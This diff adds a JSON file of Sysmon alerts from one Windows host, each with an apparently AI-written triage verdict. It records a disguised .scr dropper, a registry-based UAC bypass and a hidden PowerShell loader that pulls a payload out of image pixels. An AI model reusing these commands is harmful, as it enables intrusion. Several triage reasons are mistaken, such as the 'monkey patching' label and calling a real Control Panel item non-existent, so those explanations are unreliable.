@@ -1,0 +1,4179 @@
+[
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The file name contains a right-to-left override character (‮) masquerading as a legitimate executable, which is a classic technique used by attackers to evade detection and bypass security filters.",
+  "count": 1,
+  "first": "2020-05-02T02:55:56",
+  "last": "2020-05-02T02:55:56",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:55:56",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 15,
+   "rule": 92064,
+   "title": "Executed suspicious process with right to left override character in binary file, possible malicious file masquerading",
+   "fields": {
+    "parentCommandLine": "C:\\windows\\Explorer.EXE",
+    "commandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+    "currentDirectory": "C:\\ProgramData\\shared\\",
+    "parentImage": "C:\\Windows\\explorer.exe",
+    "image": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "user": "corp\\user1"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    346422
+   ]
+  },
+  "case": 1
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a suspicious .scr file executing from a hidden folder with a suspicious filename, initiated by Explorer. The command line contains obfuscated characters and a suspicious flag (/S). This pattern is consistent with malware activity, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T02:55:59",
+  "last": "2020-05-02T02:55:59",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:55:59",
+   "computer": "PC-4",
+   "windows_event": 3,
+   "level": 15,
+   "rule": 92104,
+   "title": "Suspicious binary created network connection to 192.168.0.5:1234",
+   "fields": {
+    "destinationIsIpv6": "false",
+    "destinationIp": "192.168.0.5",
+    "destinationPort": "1234",
+    "sourceIsIpv6": "false",
+    "initiated": "true",
+    "protocol": "tcp",
+    "sourceIp": "10.0.1.4",
+    "sourcePort": "59835",
+    "image": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "user": "corp\\user1",
+    "commandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+    "parentImage": "C:\\Windows\\explorer.exe",
+    "parentCommandLine": "C:\\windows\\Explorer.EXE"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    346533
+   ]
+  },
+  "case": 2
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The executable name contains a suspicious right-to-left override character (‮) and resides in a non-standard ProgramData folder, indicating a disguised malicious script rather than normal activity.",
+  "count": 1,
+  "first": "2020-05-02T02:56:04",
+  "last": "2020-05-02T02:56:04",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:56:04",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 15,
+   "rule": 92060,
+   "title": "Suspicious process (right to left override character) spawned a subprocess",
+   "fields": {
+    "description": "Console Window Host",
+    "parentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+    "commandLine": "\\\\?\\C:\\windows\\system32\\conhost.exe --headless --width 80 --height 25 --signal 0x54c --server 0x540",
+    "currentDirectory": "C:\\ProgramData\\shared\\",
+    "parentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "image": "C:\\Windows\\System32\\conhost.exe",
+    "user": "corp\\user1",
+    "originalFileName": "CONHOST.EXE",
+    "grandparentImage": "C:\\Windows\\explorer.exe",
+    "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    346545
+   ]
+  },
+  "case": 3
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The executable name contains a suspicious right-to-left override character (‮) and resides in a non-standard system folder (ProgramData/shared). This is a classic signature of malware attempting to evade detection by obfuscating its filename.",
+  "count": 2,
+  "first": "2020-05-02T02:56:04",
+  "last": "2020-05-02T02:57:12",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:56:04",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 15,
+   "rule": 92060,
+   "title": "Suspicious process (right to left override character) spawned a subprocess",
+   "fields": {
+    "description": "Windows Command Processor",
+    "parentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+    "commandLine": "\"C:\\windows\\system32\\cmd.exe\"",
+    "currentDirectory": "C:\\ProgramData\\shared\\",
+    "parentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "image": "C:\\Windows\\System32\\cmd.exe",
+    "user": "corp\\user1",
+    "originalFileName": "Cmd.Exe",
+    "grandparentImage": "C:\\Windows\\explorer.exe",
+    "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    346562
+   ]
+  },
+  "case": 4
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a malicious script file dropped in a common malware folder, executed via PowerShell, and launched by a suspicious executable in ProgramData. This chain of events is characteristic of a malware infection, not normal office activity.",
+  "count": 4,
+  "first": "2020-05-02T02:56:14",
+  "last": "2020-05-02T02:59:05",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:56:14",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_0gslifez.da2.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\cmd.exe",
+    "parentCommandLine": "\"C:\\windows\\system32\\cmd.exe\"",
+    "grandparentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "grandparentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    346794
+   ]
+  },
+  "case": 5
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The executable name 'cod.3aka3.scr' contains suspicious characters and is located in a non-standard ProgramData folder, indicating a potential malicious script masquerading as a system process.",
+  "count": 1,
+  "first": "2020-05-02T02:57:12",
+  "last": "2020-05-02T02:57:12",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:57:12",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 15,
+   "rule": 92060,
+   "title": "Suspicious process (right to left override character) spawned a subprocess",
+   "fields": {
+    "description": "Console Window Host",
+    "parentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+    "commandLine": "\\\\?\\C:\\windows\\system32\\conhost.exe --headless --width 80 --height 25 --signal 0x474 --server 0x50c",
+    "currentDirectory": "C:\\ProgramData\\shared\\",
+    "parentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "image": "C:\\Windows\\System32\\conhost.exe",
+    "user": "corp\\user1",
+    "originalFileName": "CONHOST.EXE",
+    "grandparentImage": "C:\\Windows\\explorer.exe",
+    "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    347968
+   ]
+  },
+  "case": 6
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a complex script to manipulate pixel data from an image file, likely to create a steganographic payload or exfiltrate data. This activity is highly suspicious and indicative of an attack, not normal office work.",
+  "count": 1,
+  "first": "2020-05-02T02:58:18",
+  "last": "2020-05-02T02:58:18",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:18",
+   "computer": "PC-4",
+   "windows_event": 13,
+   "level": 12,
+   "rule": 92305,
+   "title": "Command interpreter added to registry key associated to UAC bypass by auto-elevated processes",
+   "fields": {
+    "targetObject": "HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command\\(Default)",
+    "details": "powershell.exe -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[0.",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\cmd.exe",
+    "parentCommandLine": "\"C:\\windows\\system32\\cmd.exe\"",
+    "grandparentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "grandparentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S"
+   },
+   "too_long": [
+    "details"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    348643
+   ]
+  },
+  "case": 7
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell was launched from a suspicious script in ProgramData\\shared\\cod.3aka3.scr, which explicitly claims to perform a UAC bypass. This is a classic malware signature attempting to evade security controls, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T02:58:30",
+  "last": "2020-05-02T02:58:30",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:30",
+   "computer": "PC-4",
+   "windows_event": 13,
+   "level": 12,
+   "rule": 92306,
+   "title": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe added to the registry a subkey associated with UAC bypass by auto-elevated processes",
+   "fields": {
+    "targetObject": "HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command\\DelegateExecute",
+    "details": "(Empty)",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\cmd.exe",
+    "parentCommandLine": "\"C:\\windows\\system32\\cmd.exe\"",
+    "grandparentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+    "grandparentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    348647
+   ]
+  },
+  "case": 8
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log contains a complex PowerShell command manipulating pixel data to create a 'monkey.png' image, which is a classic signature of a 'monkey patching' attack used to bypass security controls. The use of 'bypass' execution policy and hidden windows further indicates malicious intent.",
+  "count": 1,
+  "first": "2020-05-02T02:58:44",
+  "last": "2020-05-02T02:58:44",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:44",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 14,
+   "rule": 92062,
+   "title": "Powershell launched with a High integrity level by C:\\Windows\\System32\\control.exe",
+   "fields": {
+    "description": "Windows PowerShell",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "currentDirectory": "C:\\windows\\system32\\",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "user": "corp\\user1",
+    "originalFileName": "PowerShell.EXE",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349211
+   ]
+  },
+  "case": 9
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The command line explicitly requests 'Microsoft.BackupAndRestoreCenter', a non-existent legitimate Windows component. This indicates a malicious actor attempting to inject code into Explorer to impersonate a fake system utility, likely to deceive users or bypass security checks.",
+  "count": 3,
+  "first": "2020-05-02T02:58:44",
+  "last": "2020-05-02T02:58:44",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:44",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\Windows\\System32\\control.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\Windows\\System32\\control.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < SHELL32.dll < control.exe < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "parentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" ",
+    "grandparentImage": "C:\\Windows\\System32\\cmd.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\cmd.exe\""
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349237
+   ]
+  },
+  "case": 10
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing code to manipulate pixel data from an image file named 'monkey.png' and perform bitwise operations, which is characteristic of malware obfuscation or image-based steganography, not normal office activity.",
+  "count": 7,
+  "first": "2020-05-02T02:58:44",
+  "last": "2020-05-02T02:58:44",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:44",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < PowerShell.exe < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349421
+   ]
+  },
+  "case": 11
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script performs pixel manipulation on an image file to create a steganographic payload, then executes it via IEX. This is a classic malware technique for hiding malicious code within an image, not a legitimate office task.",
+  "count": 1,
+  "first": "2020-05-02T02:58:44",
+  "last": "2020-05-02T02:58:44",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:44",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_phtylp2f.clc.ps1",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349577
+   ]
+  },
+  "case": 12
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script performs pixel manipulation on an image named 'monkey.png' to create a steganographic payload, then executes it via IEX. This is a classic malware delivery technique, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T02:58:45",
+  "last": "2020-05-02T02:58:45",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:45",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.dll",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349713
+   ]
+  },
+  "case": 13
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script performs pixel manipulation on an image file to create a steganographic payload, a classic technique for hiding malicious code. This is not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T02:58:45",
+  "last": "2020-05-02T02:58:45",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:45",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.cmdline",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349714
+   ]
+  },
+  "case": 14
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a command to manipulate pixel data from an image file named 'monkey.png' and encoding it into bytes, a technique commonly used to hide malicious payloads within images (steganography). This is not standard office activity.",
+  "count": 1,
+  "first": "2020-05-02T02:58:45",
+  "last": "2020-05-02T02:58:45",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:58:45",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.dll",
+    "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+    "commandLine": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig /fullpaths @\"C:\\Users\\user1\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.cmdline\"",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    349789
+   ]
+  },
+  "case": 15
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The PowerShell script performs pixel manipulation on an image file to create a custom payload, bypasses execution policies, and runs under a hidden window. This behavior is characteristic of malware exfiltration or C2 communication, not legitimate Sysinternals Suite usage.",
+  "count": 1,
+  "first": "2020-05-02T02:59:42",
+  "last": "2020-05-02T02:59:42",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T02:59:42",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 14,
+   "rule": 92212,
+   "title": "Suspicious file compression activity by powershell: C:\\Users\\user1\\Downloads\\SysinternalsSuite.zip",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\Downloads\\SysinternalsSuite.zip",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+    "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\control.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+    "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+    "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    357066
+   ]
+  },
+  "case": 16
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script attempts to extract a hidden pixel from an image file named 'monkey.png' and exfiltrate it via Base64 encoding, a classic technique for stealing credentials or data from a compromised system.",
+  "count": 7,
+  "first": "2020-05-02T03:00:13",
+  "last": "2020-05-02T03:08:34",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:00:13",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_5zhewhab.noq.ps1",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    359470
+   ]
+  },
+  "case": 17
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The PowerShell command constructs a malicious image from a file named 'monkey.png' and performs bitwise manipulation on pixel data, a classic signature of a steganography payload used to hide malware or exfiltrate data.",
+  "count": 2,
+  "first": "2020-05-02T03:01:03",
+  "last": "2020-05-02T03:01:03",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:01:03",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < System.ni.dll < UNKNOWN",
+    "grantedAccess": "0x1000",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
